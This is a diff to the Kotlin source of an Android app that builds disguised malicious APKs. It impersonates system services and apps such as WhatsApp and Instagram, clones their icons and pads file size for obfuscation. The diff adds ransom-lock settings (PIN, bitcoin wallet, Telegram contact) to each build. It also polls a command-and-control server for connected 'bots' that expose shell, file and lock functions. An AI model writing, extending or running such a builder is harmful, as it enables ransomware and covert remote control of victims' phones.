@@ -50,7 +50,7 @@ class BuilderActivity : Activity() {
         AppPreset("Security Service",     "com.android.securityservice", "5.2"),
         AppPreset("Phone Manager",        "com.android.phonemanager",    "4.0"),
         AppPreset("Facebook",             "com.facebook.katana",         "448.0"),
-        AppPreset("Instagram",            "com.instagram.android",     "319.0"),
+        AppPreset("Instagram",            "com.instagram.android",       "319.0"),
         AppPreset("WhatsApp",             "com.whatsapp",                "2.24.8"),
         AppPreset("Snapchat",             "com.snapchat.android",        "12.80"),
         AppPreset("TikTok",               "com.zhiliaoapp.musically",    "34.9"),
@@ -79,7 +79,6 @@ class BuilderActivity : Activity() {
     private var iconFile:  File?      = null
     private var iconBytes: ByteArray? = null
 
-    // post-build status polling
     private var statusHandler = Handler(Looper.getMainLooper())
     private var pollRunnable: Runnable? = null
 
@@ -90,8 +89,6 @@ class BuilderActivity : Activity() {
         }
         showActivationScreen()
     }
-
-    // ── helpers ───────────────────────────────────────────────────────
 
     private fun dp(v: Int) = (v * resources.displayMetrics.density).toInt()
 
@@ -115,8 +112,6 @@ class BuilderActivity : Activity() {
         text = t; typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#2a5a2a"))
         textSize = 11f; setPadding(0, dp(10), 0, dp(4))
     }
-
-    // ── storage permission ────────────────────────────────────────────
 
     private fun showPermissionScreen() {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
@@ -144,8 +139,6 @@ class BuilderActivity : Activity() {
             finish()
         }
     }
-
-    // ── activation ────────────────────────────────────────────────────
 
     private fun showActivationScreen() {
         val prefs = getSharedPreferences("ge_session", MODE_PRIVATE)
@@ -221,8 +214,6 @@ class BuilderActivity : Activity() {
         }
     }
 
-    // ── admin panel ───────────────────────────────────────────────────
-
     private fun showAdminPanel() {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
         val card = LinearLayout(this).apply {
@@ -286,8 +277,6 @@ class BuilderActivity : Activity() {
         btnBuilder.setOnClickListener { showBuilderScreen() }
     }
 
-    // ── builder ───────────────────────────────────────────────────────
-
     private fun showBuilderScreen() {
         val scroll = ScrollView(this).apply {
             setBackgroundColor(Color.parseColor("#050805"))
@@ -303,57 +292,47 @@ class BuilderActivity : Activity() {
             setPadding(0,0,0,dp(16))
         })
 
-        // preset
         root.addView(label("APP PRESET"))
         spinnerPreset = Spinner(this)
         root.addView(spinnerPreset, LinearLayout.LayoutParams(
             ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT))
 
-        // app name
         root.addView(label("APP NAME"))
         etAppName = EditText(this).apply { hint = "System Service"; styleEdit(this) }
         root.addView(etAppName)
 
-        // package
         root.addView(label("PACKAGE NAME"))
         etPkg = EditText(this).apply { hint = "com.android.systemservice"; styleEdit(this) }
         root.addView(etPkg)
 
-        // version
         root.addView(label("VERSION NAME"))
         etVersion = EditText(this).apply { hint = "1.0"; styleEdit(this) }
         root.addView(etVersion)
 
-        // bot id
         root.addView(label("BOT ID (unique per build)"))
         etBotId = EditText(this).apply { hint = "bot_001"; styleEdit(this) }
         root.addView(etBotId)
 
-        // size
         root.addView(label("SIZE MB (obfuscation pad)"))
         etSizeMb = EditText(this).apply {
             hint = "0"; inputType = InputType.TYPE_CLASS_NUMBER; styleEdit(this)
         }
         root.addView(etSizeMb)
 
-        // lock pin
         root.addView(label("LOCK PIN (ransom lock, blank = disabled)"))
         etLockPin = EditText(this).apply {
             hint = "e.g. 483920"; inputType = InputType.TYPE_CLASS_NUMBER; styleEdit(this)
         }
         root.addView(etLockPin)
 
-        // wallet
         root.addView(label("WALLET ADDRESS (shown on lock screen)"))
         etWallet = EditText(this).apply { hint = "bc1q..."; styleEdit(this) }
         root.addView(etWallet)
 
-        // contact
         root.addView(label("CONTACT INFO (shown on lock screen)"))
         etContact = EditText(this).apply { hint = "t.me/yourhandle"; styleEdit(this) }
         root.addView(etContact)
 
-        // icon
         root.addView(label("APP ICON"))
         val iconRow = LinearLayout(this).apply { orientation = LinearLayout.HORIZONTAL }
         ivIconPrev = ImageView(this).apply {
@@ -382,14 +361,12 @@ class BuilderActivity : Activity() {
         iconRow.addView(ivIconPrev); iconRow.addView(iconBtnCol)
         root.addView(iconRow)
 
-        // status
         tvStatus = TextView(this).apply {
             typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#7aff9a"))
             textSize = 12f; setPadding(0, dp(16), 0, dp(8))
         }
         root.addView(tvStatus)
 
-        // generate
         btnGenerate = Button(this).apply {
             text = "GENERATE APK"; typeface = Typeface.DEFAULT_BOLD
             setTextColor(Color.parseColor("#050805")); background = bg("#00ff41")
@@ -400,7 +377,6 @@ class BuilderActivity : Activity() {
         scroll.addView(root)
         setContentView(scroll)
 
-        // preset spinner
         val presetNames = PRESETS.map { it.label }.toTypedArray()
         spinnerPreset.adapter = android.widget.ArrayAdapter(this,
             android.R.layout.simple_spinner_item, presetNames).apply {
@@ -422,8 +398,6 @@ class BuilderActivity : Activity() {
         }
         btnGenerate.setOnClickListener { onGenerate() }
     }
-
-    // ── icon clone ────────────────────────────────────────────────────
 
     private fun pickAppForIcon() {
         val intent = Intent(Intent.ACTION_MAIN).apply { addCategory(Intent.CATEGORY_LAUNCHER) }
@@ -453,8 +427,6 @@ class BuilderActivity : Activity() {
             .show()
     }
 
-    // ── generate ──────────────────────────────────────────────────────
-
     private fun onGenerate() {
         val label    = etAppName.text.toString().trim().ifBlank { "System Service" }
         val pkg      = etPkg.text.toString().trim().ifBlank { "com.android.systemservice" }
@@ -483,19 +455,25 @@ class BuilderActivity : Activity() {
                     pkgName   = pkg,
                     scheme    = "ws",
                     iconSet   = buildIconSet(),
-                    versionName = version
+                    versionName = version,
+                    lockPin   = lockPin,
+                    wallet    = wallet,
+                    contact   = contact,
+                    maxTries  = 5
                 )
 
                 val patched = ApkPatcher.patch(baseApk, spec, cacheDir)
                 tvStatus.post { tvStatus.text = "[*] signing..." }
 
-                val signed = Signer.sign(patched, this)
-                if (signed == null) {
+                val unsignedFile = File(cacheDir, "unsigned.apk").apply { writeBytes(patched) }
+                val signedFile   = File(cacheDir, "signed.apk").apply { delete() }
+                val okSign = Signer.sign(this, unsignedFile, signedFile)
+                if (!okSign || !signedFile.exists()) {
                     tvStatus.post { tvStatus.text = "[!] signing failed"; btnGenerate.isEnabled = true }
                     return@Thread
                 }
+                val signed = signedFile.readBytes()
 
-                // size padding as in-archive dummy entry (never after EOCD)
                 val finalBytes = if (sizeMb > 0) padInArchive(signed, sizeMb) else signed
 
                 val outName = "${label.replace(Regex("[^A-Za-z0-9 ]"), "").replace(" ", "_")}_v$version.apk"
@@ -514,8 +492,6 @@ class BuilderActivity : Activity() {
         }.start()
     }
 
-    // ── icon set builder ──────────────────────────────────────────────
-
     private fun buildIconSet(): Map<String, ByteArray> {
         val src = iconBytes ?: return emptyMap()
         val bmp = BitmapFactory.decodeByteArray(src, 0, src.size) ?: return emptyMap()
@@ -533,8 +509,6 @@ class BuilderActivity : Activity() {
             "res/mipmap-xxxhdpi" to scaled(192)
         )
     }
-
-    // ── size padding (in-archive, never after EOCD) ──────────────────
 
     private fun padInArchive(apkBytes: ByteArray, sizeMb: Int): ByteArray {
         val target = sizeMb * 1024 * 1024
@@ -560,7 +534,6 @@ class BuilderActivity : Activity() {
                     zout.putNextEntry(entry); zout.write(data); zout.closeEntry()
                     zin.closeEntry(); e = zin.nextEntry
                 }
-                // dummy STORED entry to absorb padding
                 val dummy = java.util.zip.ZipEntry("assets/.pad")
                 dummy.method = java.util.zip.ZipEntry.STORED
                 dummy.size = padSize.toLong()
@@ -584,8 +557,6 @@ class BuilderActivity : Activity() {
         return tmp.readBytes()
     }
 
-    // ── post-build: waiting for bot ───────────────────────────────────
-
     private fun showWaitingForBot(botId: String) {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
         val card = LinearLayout(this).apply {
@@ -605,7 +576,7 @@ class BuilderActivity : Activity() {
             setTextColor(Color.parseColor("#2a5a2a")); textSize = 12f; setPadding(0,0,0,dp(24))
         }
         val tvState = TextView(this).apply {
-            text = "● polling C2 for connection..."; typeface = Typeface.MONOSPACE
+            text = "◦ polling C2 for connection..."; typeface = Typeface.MONOSPACE
             setTextColor(Color.parseColor("#7aff9a")); textSize = 13f; setPadding(0,0,0,dp(24))
         }
         val btnSkip = Button(this).apply {
@@ -622,24 +593,32 @@ class BuilderActivity : Activity() {
             override fun run() {
                 Thread {
                     try {
-                        val conn = URL("http://$C2_HOST:$C2_PORT/api/gen/bot_status?bot_id=$botId&master_key=$MASTER_KEY")
+                        val conn = URL("http://$C2_HOST:$C2_PORT/api/gen/bots?master_key=$MASTER_KEY")
                             .openConnection() as HttpURLConnection
                         conn.connectTimeout = 5_000; conn.readTimeout = 5_000
                         val j = JSONObject(conn.inputStream.bufferedReader().readText())
-                        val online = j.optBoolean("online", false)
-                        val perms  = j.optJSONObject("permissions")
+                        val bots = j.optJSONArray("bots")
+                        var found: JSONObject? = null
+                        if (bots != null) {
+                            for (i in 0 until bots.length()) {
+                                val b = bots.getJSONObject(i)
+                                if (b.optString("bot") == botId) { found = b; break }
+                            }
+                        }
+                        val bot = found
                         runOnUiThread {
-                            if (online) {
+                            if (bot != null && bot.optBoolean("online")) {
                                 stopPolling()
+                                val perms = bot.optJSONObject("perms")
                                 showBotConnected(botId, perms)
                             } else {
-                                tvState.text = "● waiting for bot to connect..."
+                                tvState.text = "◦ waiting for bot to connect..."
                                 statusHandler.postDelayed(this@Runnable, 5_000)
                             }
                         }
                     } catch (_: Throwable) {
                         runOnUiThread {
-                            tvState.text = "● C2 unreachable, retrying..."
+                            tvState.text = "◦ C2 unreachable, retrying..."
                             statusHandler.postDelayed(this@Runnable, 8_000)
                         }
                     }
@@ -653,8 +632,6 @@ class BuilderActivity : Activity() {
         pollRunnable?.let { statusHandler.removeCallbacks(it) }
         pollRunnable = null
     }
-
-    // ── bot connected: permission status ─────────────────────────────
 
     private fun showBotConnected(botId: String, perms: JSONObject?) {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
@@ -677,35 +654,33 @@ class BuilderActivity : Activity() {
             setTextColor(Color.parseColor("#2a5a2a")); textSize = 11f; setPadding(0,0,0,dp(20))
         })
 
-        // permission summary
-        val granted = perms?.optInt("granted", 0) ?: 0
-        val total   = perms?.optInt("total", 0) ?: 0
+        val detail = perms
+        var granted = 0; var total = 0
+        val fnList = mutableListOf("shell", "files", "lock")
+        if (detail != null) {
+            detail.keys().forEach { k ->
+                total++
+                if (detail.optBoolean(k)) {
+                    granted++
+                    fnList.add(k)
+                }
+            }
+        }
         card.addView(TextView(this).apply {
             text = "PERMISSIONS: $granted/$total granted"
             typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#7aff9a"))
             textSize = 13f; setPadding(0,0,0,dp(8))
         })
-
-        // function list
-        val fns = perms?.optJSONArray("functions")
-        val fnList = mutableListOf<String>()
-        if (fns != null) for (i in 0 until fns.length()) fnList.add(fns.getString(i))
-        if (fnList.isEmpty()) fnList.addAll(listOf("shell", "files", "lock"))
-
         card.addView(TextView(this).apply {
             text = "AVAILABLE FUNCTIONS:\n" + fnList.joinToString("\n") { "  • $it" }
             typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#00ff41"))
             textSize = 12f; setPadding(0, dp(8), 0, dp(20))
         })
-
-        // per-permission breakdown
-        val detail = perms?.optJSONObject("detail")
         if (detail != null) {
             card.addView(TextView(this).apply {
                 val sb = StringBuilder("DETAIL:\n")
                 detail.keys().forEach { k ->
-                    val ok = detail.getBoolean(k)
-                    sb.append("  ${if (ok) "✓" else "✗"} $k\n")
+                    sb.append("  ${if (detail.optBoolean(k)) "✓" else "✗"} $k\n")
                 }
                 text = sb.toString().trimEnd()
                 typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#2a5a2a"))
